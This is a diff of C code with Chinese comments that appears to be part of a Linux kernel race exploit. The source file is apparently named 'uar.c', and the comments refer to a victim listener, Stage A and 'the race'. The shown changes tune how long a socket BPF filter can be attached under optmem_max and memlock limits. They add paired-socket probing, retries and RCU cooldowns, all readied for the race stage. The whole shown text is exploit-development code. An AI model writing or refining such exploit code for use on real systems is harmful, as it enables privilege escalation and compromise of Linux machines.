@@ -343,32 +343,6 @@ static void probe_cgroup(void)
     }
 }
 
-/* 合成一条 N 指令、语义合法的过滤器：用来找出「多长的过滤器还能挂上」。
- * 交错跳转/包读取都不需要，只要 verifier 通过。 */
-static int probe_filter_size(unsigned int n, unsigned int *errno_out)
-{
-    struct sock_filter *prog = calloc(n, sizeof(*prog));
-    unsigned int i;
-    int fd, err;
-
-    if (prog == NULL)
-        return -1;
-    for (i = 0; i + 1 < n; i++)
-        prog[i] = insn(BPF_ALU | BPF_ADD | BPF_K, 0, 0, 0);
-    prog[n - 1] = insn(BPF_RET | BPF_K, 0, 0, 0xffffffffU);
-    fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
-    if (fd < 0) {
-        err = errno;
-        free(prog);
-        *errno_out = (unsigned int)err;
-        return -1;
-    }
-    err = attach_filter_n(fd, prog, n);
-    close(fd);
-    free(prog);
-    *errno_out = (unsigned int)err;
-    return 0;
-}
 
 static unsigned int g_filter_cap;
 
@@ -378,7 +352,6 @@ static void probe_env(void)
     long before, hard, after;
     struct rlimit rl;
     int fd, e_af = 0, e_ret1 = 0;
-    unsigned int e = 0;
 
     /* BPF 程序按页计入 memcg / memlock。9.684 真机读数：memlock 软上限 64 KiB、
      * 「2K 条能挂、4K 条 ENOMEM」。开跑前先把软上限抬到硬上限，再看还能挂多长。 */
@@ -402,25 +375,26 @@ static void probe_env(void)
      * 而是 net.core.optmem_max —— 6.6 的 __sk_attach_prog 算 fsize = len*8 + 80，
      * 与 sysctl_optmem_max 比较后返回 ENOMEM（本机 20480 ⇒ 上限 2550 条）。
      * 9.685 的阶梯探测每个失败档都会先向 memlock 计入再经 RCU 释放，把后续探测
-     * 全污染，真机上因此只挑到 512 条。这里按 optmem 算上限，只探一次。 */
+     * 全污染，真机上因此只挑到 512 条。这里只按 optmem 算上限，探测统一交给
+     * pick_hot_insns()（成对挂载，见下）。 */
     {
         long optmem = read_long_file("/proc/sys/net/core/optmem_max");
         long cap = BPF_MAXINSNS;
-        int e_cap = -1;
 
-        if (optmem > 80) {
-            cap = (optmem - 80) / 8;
+        /* __sk_attach_prog 的两道检查都拿 len*8+80 与 optmem_max 比，第二道是
+         * sk_omem_alloc + fsize >= optmem_max（b.hs），全新 socket 上
+         * sk_omem_alloc 为 0，所以 8n+80 必须严格小于上限（2549 而非 2550）。 */
+        if (optmem > 88) {
+            cap = (optmem - 80) / 8 - 1;
             if (cap > (long)BPF_MAXINSNS)
                 cap = BPF_MAXINSNS;
             if (cap < (long)HOT_MIN_INSNS)
                 cap = HOT_MIN_INSNS;
         }
         g_filter_cap = (unsigned int)cap;
-        if (probe_filter_size(g_filter_cap, &e) == 0)
-            e_cap = (int)e;
-        printf("[*] probe af_inet=%d filter1=%d filter_cap=%u err=%d"
-               " optmem=%ld\n",
-               e_af, e_ret1, g_filter_cap, e_cap, optmem);
+        printf("[*] probe af_inet=%d filter1=%d filter_cap=%u optmem=%ld"
+               " memlock=%ld\n",
+               e_af, e_ret1, g_filter_cap, optmem, rlim_cur(RLIMIT_MEMLOCK));
     }
     printf("[*] limits nofile=%ld as=%ld memlock=%ld nproc=%ld optmem=%ld"
            " rmem_max=%ld somaxconn=%ld jit_limit=%ld\n",
@@ -870,17 +844,40 @@ static struct sock_filter *build_hot_filter(unsigned int x_divs,
     return p;
 }
 
+/* 一次探测：把同一个 prog 挂到两个 socket 上。Stage A 每轮要挂 victim listener
+ * 与辅助 rx 各一次（uar.c 的 make_aux_pair / make_victim），两个内核 prog 共享
+ * 同一份 RLIMIT_MEMLOCK（本机软硬都是 64 KiB），只探一个 socket 会高估能力。 */
+static int probe_pair(struct sock_filter *prog, unsigned int n)
+{
+    int fd[2] = { -1, -1 };
+    int err = 0, i;
+
+    for (i = 0; i < 2 && err == 0; i++) {
+        fd[i] = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
+        if (fd[i] < 0)
+            err = errno;
+        else
+            err = attach_filter_n(fd[i], prog, n);
+    }
+    for (i = 0; i < 2; i++)
+        if (fd[i] >= 0)
+            close(fd[i]);
+    return err;
+}
+
 /* 用真实指令形态探测「本机还能挂多长的 hot filter」：合成的 ADD 序列与真实的
  * 包读取 + 取模序列在 JIT 后大小不同，只有用真过滤器试才作数。
- * 环境变量 UAR_FILTER_INSNS 可强制指定长度（调试用）。 */
+ * 环境变量 UAR_FILTER_INSNS 强制长度、UAR_FILTER_SLEEP_MS 调整冷却（调试用）。 */
 static unsigned int pick_hot_insns(unsigned int x_divs)
 {
     const char *env = getenv("UAR_FILTER_INSNS");
-    static const unsigned int frac_num[5] = { 1, 3, 2, 1, 1 };
+    const char *env_ms = getenv("UAR_FILTER_SLEEP_MS");
+    static const unsigned int frac_num[5] = { 1, 3, 1, 1, 1 };
     static const unsigned int frac_den[5] = { 1, 4, 2, 3, 4 };
     unsigned int cand[8];
-    unsigned int ncand = 0, want = 0, i;
+    unsigned int ncand = 0, want = 0, i, k;
     unsigned int cap = g_filter_cap != 0U ? g_filter_cap : BPF_MAXINSNS;
+    unsigned int sleep_ms = 1500;
 
     if (env != NULL) {
         long v = strtol(env, NULL, 10);
@@ -888,52 +885,72 @@ static unsigned int pick_hot_insns(unsigned int x_divs)
         if (v >= (long)HOT_MIN_INSNS && v <= (long)BPF_MAXINSNS)
             want = (unsigned int)v;
     }
-    /* 候选从 optmem 上限往下取，不再试必然 ENOMEM 的档：失败档会先向 memlock
-     * 计入再经 RCU 释放，把紧跟着的探测一起拖垮（9.685 真机只挑到 512 条）。 */
+    if (env_ms != NULL) {
+        long v = strtol(env_ms, NULL, 10);
+
+        if (v >= 50 && v <= 10000)
+            sleep_ms = (unsigned int)v;
+    }
+    /* 候选从 optmem 上限往下取：上限档本身几乎必然 ENOMEM（8n+80 贴着
+     * optmem_max），但它能立刻告诉我们「这台机最多就这么长」。 */
     for (i = 0; i < 5U; i++) {
         unsigned int n = (unsigned int)(((unsigned long long)cap *
                                         frac_num[i]) /
                                        frac_den[i]);
-        unsigned int k;
+        unsigned int j;
         bool dup = false;
 
         if (n > BPF_MAXINSNS)
             n = BPF_MAXINSNS;
         if (n < HOT_MIN_INSNS)
             n = HOT_MIN_INSNS;
-        for (k = 0; k < ncand; k++)
-            if (cand[k] == n)
+        for (j = 0; j < ncand; j++)
+            if (cand[j] == n)
                 dup = true;
         if (!dup)
             cand[ncand++] = n;
     }
-    /* 程序按页计入 memlock、释放走 RCU：先让前面探测的额度落下去再挑。 */
-    usleep(200000);
+    /* 程序按页计入 memlock、释放走 RCU：先让前面的额度落下去再挑。 */
+    usleep(300000);
     for (i = 0; i < ncand; i++) {
         unsigned int n = want != 0U ? want : cand[i];
         struct sock_filter *prog;
-        int fd, err;
+        int attempt, err = 0;
 
         prog = build_hot_filter(x_divs, n);
-        if (prog == NULL)
-            continue;
-        fd = socket(AF_INET, SOCK_STREAM | SOCK_NONBLOCK | SOCK_CLOEXEC, 0);
-        if (fd < 0) {
-            free(prog);
+        if (prog == NULL) {
+            printf("[!] build_hot_filter rejected insns=%u\n", n);
+            fflush(stdout);
             continue;
         }
-        err = attach_filter_n(fd, prog, n);
-        close(fd);
+        /* 同一长度试两次：第一次失败若只是上一个 prog 还没被 RCU 放掉，
+         * 冷却后第二次会成功；两次都失败才说明这个长度真的挂不上。 */
+        for (attempt = 0; attempt < 2; attempt++) {
+            err = probe_pair(prog, n);
+            printf("[*] hot filter try insns=%u err=%d pair=1 attempt=%d\n", n,
+                   err, attempt + 1);
+            fflush(stdout);
+            if (err == 0)
+                break;
+            if (attempt == 0)
+                usleep((useconds_t)sleep_ms * 1000U);
+        }
         free(prog);
-        printf("[*] hot filter try insns=%u err=%d\n", n, err);
-        if (err == 0)
+        if (err == 0) {
+            /* 探测用的两个 prog 也要 RCU 回收，否则第一轮真挂载就 ENOMEM。 */
+            usleep((useconds_t)sleep_ms * 1000U);
             return n;
+        }
         if (want != 0U)
             break;
-        usleep(120000);
+        usleep((useconds_t)sleep_ms * 1000U);
     }
+    printf("[!] no attachable hot filter length (cap=%u memlock=%ld)\n", cap,
+           rlim_cur(RLIMIT_MEMLOCK));
+    fflush(stdout);
     return 0;
 }
+
 /* -------------------------------------------------------------- the race */
 
 struct old_arg {
